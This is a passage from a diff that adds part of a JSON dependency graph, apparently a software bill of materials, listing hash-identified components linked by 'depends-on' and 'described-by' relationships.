+                "b69db207ae3dbe9b0407d69edbe028f304d4f5ab8ad0fa5c5c43b016d202aa4a@92512ceb5ee9f002",
+                "dbb5c89ba37940e4f13ac9531f5e3321ac417cb552ae712834fa41dcab0515c3@dd7422cc5e1b70df",
+                "9696dba118afa30fa6b602829fb52756fcda662bcd732395c10c5947f8c90550@58b66ecf203a2719",
+                "01890708a248df752fc952e68da1a08e1bbec75edd54ff5598808dc1fe477aca@22cafbbd0bf72794",
+                "05a73caa8d5d50de6cd0c5ed6b89155f105ed3c3a45c573db7a256a17253e26b@c18d85acdaea44d6"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "842bdf6ebb794b26eec0ee7f6a94aed0af942c315e64c45afa9675c5fee98302@2234d86856fdc4e5",
+            "to": [
+                "37ad3884aa5df680662b789f060b8b07de28aef5eee24fd74aa3e08fa9affe33@07917fea7b034d94",
+                "26cd6fa60a11a91f48cc294215079e7a022f19c8e11e55fbd87bcfd853a2fb49@c2f8c932efbcf263",
+                "ef06fc86dc25ba97fd0edd138f45939907f19780413c3148c035ac0fc31fbb1d@36411fbe9f4f071c",
+                "4fd358e5ce099ea5447a7d0328132aa07dd52272006d3aa46178720d5b2f3c99@08fbf01aa466b030",
+                "e95bd4f64cdf1091badd027c10ee7ef9fec8663f5e559cb40baa3c85565c846e@94b5f1960a3ee07a",
+                "dbb5c89ba37940e4f13ac9531f5e3321ac417cb552ae712834fa41dcab0515c3@dd7422cc5e1b70df",
+                "03b9af6bd191e20dee8f824d2398d9b78a46961d56b94c61fe8c31f6209c2a04@2f483b91254216e4"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "e262dd9221563dbc20eaf66ee34f0433c19402974fe55cb86b69a794ce24ff37@628bb2f83c55fabb",
+            "to": [
+                "8ed86529e75cf6a477bd673fb413adaec2e2456030b045e608a226728390617e@c006d1ac84ecdeb6",
+                "7fd299b6e5b4c49195c7e263786094121f5b91cbc574a45cea250ead94624d1c@cba3e0b2a14259c5",
+                "b69db207ae3dbe9b0407d69edbe028f304d4f5ab8ad0fa5c5c43b016d202aa4a@92512ceb5ee9f002",
+                "b2c362aff959647bdd4fbaae9d898c51bf4c64879c84ab26483e1af741a6cb02@d21b0c528dc0f9b0"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "6f89655816a7741750c48df2caa3223545e75312373229e5254fe7dc049bf894@c59da0c9b5d14962",
+            "to": [
+                "5c149af980266c6080aa10bb11865ded6389c676fbd89986af5d1265ff84c84d@bc15b35e35fd55f9"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "4fd358e5ce099ea5447a7d0328132aa07dd52272006d3aa46178720d5b2f3c99@08fbf01aa466b030",
+            "to": [
+                "6c42a02773e617aaec7f61ba0c2e15c0bb922ef50b34801d3ceb3299147b3bf3@0a35aae67e0c9950"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "b60763bef2800c9ce265df6ebdcf10d8d561367fa8a761268ecad0e44904dcce@08fb60fc1551a328",
+            "to": [
+                "c0edaa8d1a6dfd2baa9766f6a58d30366679c82c8a4af81fc536dfe2db93ba59@6061c4dc51236894",
+                "c2896bb62b0b22427812f5319aacebb80e7d097d39fca50110caf2e5745103db@d7810ec255214b54"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "3de116910959dc276cf2604029bba3bb2eeb82f06ad1d1346ca131e2cba5968a@731d39b7f7e7e061",
+            "to": [
+                "315a670b7660c3a38738c8d11dfea43c1f756c6226ea75e58ed2622519f8ab6b@31e0f9f53268ef8a",
+                "df37272ba6d49ffb7a6f9cd3461cd8ea90c820135c697719c2565da0550f6f01@e967ed964b21fffd",
+                "b0f6fd5c4f45056df6a38abbe9b0fe9b06eb849c97974999ca55179bed9e437d@e21c8553cf32206b",
+                "03b9af6bd191e20dee8f824d2398d9b78a46961d56b94c61fe8c31f6209c2a04@2f483b91254216e4"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "df37272ba6d49ffb7a6f9cd3461cd8ea90c820135c697719c2565da0550f6f01@e967ed964b21fffd",
+            "to": [
+                "4cdb747e47e004c8cb48e7350b0bcc3a60502bfba26769db514205fe4c217583@a12fa13294698174",
+                "7fd299b6e5b4c49195c7e263786094121f5b91cbc574a45cea250ead94624d1c@cba3e0b2a14259c5",
+                "46d8f20c1da8dc1cddf7b419bb4aaf6440896e4e5a838c25ab6f0576a08a3eaf@aa3e34103b92fa9c",
+                "dbb5c89ba37940e4f13ac9531f5e3321ac417cb552ae712834fa41dcab0515c3@dd7422cc5e1b70df"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "51871a2e6931112aec8d6b11f137b80b79b1e7bb0a00f8b9d4fd23ea42789016@cf3987a54e2a767d",
+            "to": [
+                "37ad3884aa5df680662b789f060b8b07de28aef5eee24fd74aa3e08fa9affe33@07917fea7b034d94",
+                "8ed86529e75cf6a477bd673fb413adaec2e2456030b045e608a226728390617e@c006d1ac84ecdeb6",
+                "df748c1ffcf4162ea54ced9db06e232bc6afa0640363341a84725075e7ca569a@604cb3c4b50ee218",
+                "26cd6fa60a11a91f48cc294215079e7a022f19c8e11e55fbd87bcfd853a2fb49@c2f8c932efbcf263",
+                "ef06fc86dc25ba97fd0edd138f45939907f19780413c3148c035ac0fc31fbb1d@36411fbe9f4f071c",
+                "818faf9fc3749e9684daa07b15e61b8a38de366bc066a73674965aef09d1c45b@10868775d9b1abcc",
+                "38450b540bdf2c4f9882d6d42d48992c2a76c417e607242608c526c3bc2b08db@fd5e271ac4691fa7",
+                "e262dd9221563dbc20eaf66ee34f0433c19402974fe55cb86b69a794ce24ff37@628bb2f83c55fabb",
+                "c7dc9d74496491f7dd1f9168d57bc06d40f525b5c7cdd021a253fd8831fdd84f@3c01b46e335c11fd",
+                "759ff5a1b604cba3a5a9b7d5145762ac11469950b7fde8064db50938cabf3911@63481cfea9c9fc85",
+                "4fd358e5ce099ea5447a7d0328132aa07dd52272006d3aa46178720d5b2f3c99@08fbf01aa466b030",
+                "b1709a188b2cad8f18a36160813c2d8455a7c7a912809aec65e0f8d9603e5e6f@0564830f271cf912",
+                "dbb5c89ba37940e4f13ac9531f5e3321ac417cb552ae712834fa41dcab0515c3@dd7422cc5e1b70df"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "fa1f5b3949813cd13f641587600257996385dfbcd2f35cfa83c01b93533ef04e@d2c1899d8cfe84ad",
+            "to": [
+                "26cd6fa60a11a91f48cc294215079e7a022f19c8e11e55fbd87bcfd853a2fb49@c2f8c932efbcf263",
+                "ef06fc86dc25ba97fd0edd138f45939907f19780413c3148c035ac0fc31fbb1d@36411fbe9f4f071c",
+                "e95bd4f64cdf1091badd027c10ee7ef9fec8663f5e559cb40baa3c85565c846e@94b5f1960a3ee07a",
+                "51871a2e6931112aec8d6b11f137b80b79b1e7bb0a00f8b9d4fd23ea42789016@cf3987a54e2a767d"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "9696dba118afa30fa6b602829fb52756fcda662bcd732395c10c5947f8c90550@58b66ecf203a2719",
+            "to": [
+                "dfd4ce4b3074b9db8f663c2d65f95c2fe821eed461422f2008668f10c1a9b96f@38615a9b469fb6fb",
+                "6f89655816a7741750c48df2caa3223545e75312373229e5254fe7dc049bf894@c59da0c9b5d14962"
+            ],
+            "type": "depends-on"
+        },
+        {
+            "from": "65ae7b67d282a395650b7012d20928912dd1ebbacc449c0f97d8e4b1481d999d@8ce3aa962841b4f8",
+            "to": [
+                "65ae7b67d282a395650b7012d20928912dd1ebbacc449c0f97d8e4b1481d999d@7ec53e0effaa5b1e"
+            ],
+            "type": "described-by"
+        },
+        {
+            "from": "eeb789edf08bb8b2ae02c323b7e350102ad2e028719268198d5dcb6b225febec@408257d7fe3c2f6e",
+            "to": [
+                "eeb789edf08bb8b2ae02c323b7e350102ad2e028719268198d5dcb6b225febec@cddf1bcec5cd9b8f"
+            ],
+            "type": "described-by"
+        },
+        {
+            "from": "6cefccb14d420f383cfceb2b49754b2db4c51438542e633666a81d555543b094@8adc61777ad67fde",
+            "to": [
+                "6cefccb14d420f383cfceb2b49754b2db4c51438542e633666a81d555543b094@5b9c2a8217fab2ee"
+            ],
+            "type": "described-by"
+        },
+        {
+            "from": "9a8346d3aa12f4f23a8cf1fd88acab900c532dcfdff755b687f0a1078642dbe9@1653ab9ab644c7a0",
+            "to": [
+                "9a8346d3aa12f4f23a8cf1fd88acab900c532dcfdff755b687f0a1078642dbe9@58e7db1fe627d365"
+            ],
+            "type": "described-by"
+        },
+        {
+            "from": "1c11f5d893d77b6d02690ff3f52d95733270da82e4ebe9bda10b0627d08763c7@3be0b98082e4c2d2",
+            "to": [
+                "1c11f5d893d77b6d02690ff3f52d95733270da82e4ebe9bda10b0627d08763c7@a14d9d207d7cf82b"
+            ],
+            "type": "described-by"
+        },
+        {
+            "from": "17e7559cb9d7104b62e0a104a2dc2aadbfc417b49be6ee7bd894973a1bd8ad6e@ab858eb350793f5d",
+            "to": [
+                "17e7559cb9d7104b62e0a104a2dc2aadbfc417b49be6ee7bd894973a1bd8ad6e@3302404c17fd55c9"
+            ],
+            "type": "described-by"
+        }
+    ]
+}
